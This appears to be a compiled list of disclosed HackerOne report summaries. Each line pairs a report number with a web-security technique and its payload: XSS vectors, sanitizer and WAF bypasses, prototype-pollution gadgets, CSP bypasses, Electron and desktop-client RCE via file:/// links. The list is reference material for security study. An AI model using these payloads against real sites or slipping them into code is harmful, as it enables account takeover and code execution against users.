+- **H1 #662287** — RDoc `{<html>}[link]` image-link syntax skips attribute sanitization → full-page overlay + reverse tabnabbing.
+- **H1 #684544** — IDE/debugger watch-expression constant override (`get_datetime()` returns payload) fires on collaborator re-validate.
+- **H1 #685552** — Nextcloud Windows client renders server error body in privileged dialog → `<A HREF="file:///C:/.../calc.exe">` RCE.
+- **H1 #707720** — SyntaxHighlighter code-block autolinker `/\w+:\/\/[...]/g` no protocol allowlist → `[code]javascript://%0dalert(...)[/code]`.
+- **H1 #7121** — sanitizer anchored to first line only; leading `\r\n` bypass (`\r\n<script>alert(1);</script>`).
+- **H1 #716761** — high-hex `%80`–`%FF` byte between `%2522`/`%2520` survives WAF while `%7F` filtered.
+- **H1 #724153** — Rocket.Chat Desktop admin Home Body `<iframe src="file://c:/.../hosts" onload=alert(contentDocument.body.innerHTML)>` arbitrary file read.
+- **H1 #728001** — cookie NAME reflection (`zzz<script>...</script>=zzz;path=/;domain=.mil`) → XSS on Registration.aspx.
+- **H1 #735638** — AutoLinker+Markdown space-attr breakout + `Array.prototype[Symbol.hasInstance]=eval` instanceof gadget + `onanimationiteration`.
+- **H1 #745953** — CSS-escape in function name `u\72l(http://foo.com)` evades image-proxy URL filter.
+- **H1 #753971** — htmr React lib decodes entities via real-DOM innerHTML → `#&lt;img/src/onerror=alert('xss')&gt;` fires.
+- **H1 #755354** — Rails `<%= link_to 'Back', params[:back] %>` → `?back=javascript%3Aalert(boom)%3B` javascript: href.
+- **H1 #7919** — email-ingestion sink: email Subject `<img src=x onerror=...>` renders in inbox viewer (stored via email).
+- **H1 #809012** — notevil JS-eval sandbox escape: `Object.getOwnPropertyDescriptors(fn.__proto__).constructor.bind(...)` → `pop()` → Function ctor; RCE/XSS via react-schema-form `condition`.
+- **H1 #81736** — WP post-editor mXSS `<HTML xmlns: ><audio><audio src=wp onerror=alert(0X1)>` fires on HTML-tab→Visual-tab switch.
+- **H1 #831962** — sanitizer-tooltip SVG external load: `<svg><use xlink:href=".../xss.svg#xss"/>` + `<foreignObject><iframe srcdoc>` → XSS on hover (Firefox); MIME flip via CI artifacts.
+- **H1 #836649** — reference-redaction double-encode: `data-original` stores HTML-encoded content, redactor decodes on re-render; data-remote/data-type=script CSP bypass.
+- **H1 #84601** — `.test` extension passing `.html` reject → no Content-Type → MIME-sniff XSS; AppCache manifest → victim-persistent XSS.
+- **H1 #85488** — unicode-escape length-limit bypass: `</script><script src=/ñ.xyz>` (`ñ`→`\u00f1`, `/\u00f1` parses as `//u00f1` comment).
+- **H1 #862882** — user GTM container ID script sink `redditmedia.com/gtm/jail?id=GTM-<attacker>`; cookie-bomb DoS.
+- **H1 #87168** — URL param breaks server-generated share-button `onclick="window.open('...u=<URL>')"` → `?x=');alert(1)//`.
+- **H1 #87577** — stored username → Flash widget same-origin external SWF load.
+- **H1 #88508** — WebVTT subtitle upload → Flash player renders cue text as HTML → XSS on caption activation.
+- **H1 #88719** — VAST/VMAP `<tw:cta_open_url url="javascript:...">` → `$("<a target=_blank>").attr('href', ctaLink)`; `$.get(e)` no-datatype remote-JS.
+- **H1 #889041** — third-party ad lib `document.write` embeds page URL in JS string → `?term=#asdf'-alert(document.domain)-'asdf`.
+- **H1 #894518** — postMessage→React state: `{ast:{code:"<img onError={() => alert(...)} />"}}` rendered (Shopify Polaris).
+- **H1 #899964** — Electron RCE: overwrite `RegExp.prototype.test` + `shell.openExternal(file:///)` + `dispatchEvent(new Event('click'))`.
+- **H1 #91421** — swfupload.swf `buttonText=<a href="javascript:...">` HTML injection + `buttonAction=-120` + reload race past MouseClick.
+- **H1 #92111** — outbound email greets by name unescaped → `"><img src=c onerror=alert(1)>` in "Hi <name>" body.
+- **H1 #921635** — Cloud-Save settings API localStorage XSS; 30-char limit bypassed with `"><svg/onload=eval(\`'+URL)>` reading fragment.
+- **H1 #938683** — Froala code-view→rich-view re-parse sink: `<iframe srcdoc>` executes on switch back.
+- **H1 #949513** — Rails ActiveStorage ProxyController `?disposition=inline` serves SVG/HTML inline with no CSP; redirect→proxy rewrite.
+- **H1 #950190** — GitLab CI stored XSS: job/dependency NAMES in `.html_safe` build `failure_message`; `<iframe srcdoc>` fires despite CSP.
+- **H1 #95640** — JWPlayer `params[vars][logo][link]=data:text/html;base64,...` setup() var injection → clickable logo JS.
+- **H1 #96229** — `window.name` carrier past length limit: `<svg onload=eval(name)>` + attacker iframe sets name.
+- **H1 #963155** — Referer-gated download smuggling: `.torrent` only with Referer, else `.bat` → RCE/XSS on localhost.
+- **H1 #974271** — `[dailymotion id=x8oma9"><svg/onload=prompt(1)>]` media-embed shortcode param → stored XSS.
+- **H1 #97657** — legacy Java Applet `.class`/`.jar` served as `image/jpeg` → active content from trusted origin.
+- **H1 #979204** — `\uXXXX`-escape bypass of HTML-encoding in DOM element-creation flow.
+- **H1 #98012** — Cloudflare bypass via payload in param NAME: `'+document.write\`${unescape...}\`+'` in generated-demo JS.
+- **H1 #982291** — CSS octal-escape style bypass `url(cid://\00003c...)` → inject `<form>` + Stimulus `data-controller` CSRF auto-submit, no `<script>`.
+- **H1 #986386** — Wistia `?__proto__.innerHTML=` prototype pollution → `elem.fromObject` gadget XSS; CSP bypass via `*.cloudflare.com` angular.js in srcdoc `ng-csp` iframe.
+- **H1 #993670** — Brave iOS U2F postMessage (no origin check) → `version` param into `evaluateJavaScript` → UXSS on top frame.
+- **H1 #998398** — Swiftype `#__proto__[asd]=alert(1)` deparam-in-hash pollution → `$.each(config.install.hooks, eval)` gadget.
